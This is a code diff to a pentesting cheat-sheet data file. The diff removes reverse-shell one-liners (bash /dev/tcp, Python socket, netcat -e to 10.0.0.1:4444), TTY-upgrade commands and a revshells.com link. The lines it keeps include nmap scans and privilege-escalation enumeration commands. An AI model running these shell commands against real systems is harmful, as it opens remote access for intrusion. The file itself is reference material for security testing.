@@ -28,17 +28,6 @@ export const CHEATS = [
     ["UDP top ports", "sudo nmap -sU --top-ports 50 TARGET"],
     ["Vuln scripts", "nmap --script vuln TARGET"],
   ]},
-  { id: "revshell", name: "Reverse shells", cat: "Shells", lines: [
-    ["Bash", "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"],
-    ["Python3", "python3 -c 'import socket,os,pty;s=socket.socket();s.connect((\"10.0.0.1\",4444));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn(\"/bin/sh\")'"],
-    ["Netcat", "nc -e /bin/sh 10.0.0.1 4444"],
-    ["Listener", "nc -lvnp 4444"],
-  ]},
-  { id: "tty", name: "Upgrade shell (TTY)", cat: "Shells", lines: [
-    ["Spawn PTY", "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'"],
-    ["Background + stty", "Ctrl+Z ; stty raw -echo; fg ; export TERM=xterm"],
-    ["Socat full TTY", "socat file:`tty`,raw,echo=0 tcp-listen:4444"],
-  ]},
   { id: "privesc", name: "Linux privesc", cat: "Privesc", lines: [
     ["SUID binaries", "find / -perm -4000 -type f 2>/dev/null"],
     ["Sudo rights", "sudo -l"],
@@ -111,7 +100,6 @@ export const RESOURCES = [
   { name: "Exploit-DB", tag: "Exploits", desc: "Public exploits & shellcode archive.", url: "https://www.exploit-db.com/" },
   { name: "MITRE ATT&CK", tag: "Framework", desc: "Adversary tactics & techniques matrix.", url: "https://attack.mitre.org/" },
   { name: "CyberChef", tag: "Tools", desc: "The cyber swiss-army knife for data.", url: "https://gchq.github.io/CyberChef/" },
-  { name: "revshells.com", tag: "Tools", desc: "Generate reverse shells for any language.", url: "https://www.revshells.com/" },
   { name: "CrackStation", tag: "Cracking", desc: "Free hash lookup (huge rainbow tables).", url: "https://crackstation.net/" },
   { name: "SecLists", tag: "Wordlists", desc: "The security tester's wordlist collection.", url: "https://github.com/danielmiessler/SecLists" },
   { name: "Shodan", tag: "Recon", desc: "Search engine for internet-connected devices.", url: "https://www.shodan.io/" },
